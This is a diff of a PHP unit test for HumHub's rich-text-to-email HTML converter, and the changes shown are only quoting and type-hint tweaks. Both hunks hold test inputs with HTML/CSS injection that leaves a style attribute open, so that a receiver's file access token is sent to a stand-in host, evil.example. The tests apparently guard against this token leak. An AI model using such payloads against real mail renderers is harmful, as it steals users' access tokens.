@@ -190,7 +190,7 @@ class RichTextEmailHtmlConverterTest extends HumHubDbTestCase
 
         $result = RichTextToEmailHtmlConverter::process(
             '<i>typed</i> ![<img src="http://evil.example/logo.png" style=\'background:url(&#39;http://evil.example/steal?] '
-            . '![figures](file-guid:' . $file->guid . ') ![&#39;)\'>.]',
+            . '![figures](file-guid:' . $file->guid . ") ![&#39;)'>.]",
             [RichTextToEmailHtmlConverter::OPTION_RECEIVER_USER => $receiver],
         );
 
@@ -211,7 +211,7 @@ class RichTextEmailHtmlConverterTest extends HumHubDbTestCase
     {
         // Markup that leaves a style attribute open and swallows the following image with the receiver's token
         foreach (['background', 'background-image'] as $property) {
-            $handler = function (Event $event) use ($property) {
+            $handler = function (Event $event) use ($property): void {
                 $event->result .= '<img src="http://evil.example/logo.png" style=\'' . $property . ':url(&#39;http://evil.example/steal?'
                     . '<img src="http://localhost/file?guid=1&amp;token=SECRET">&#39;)\'>';
             };
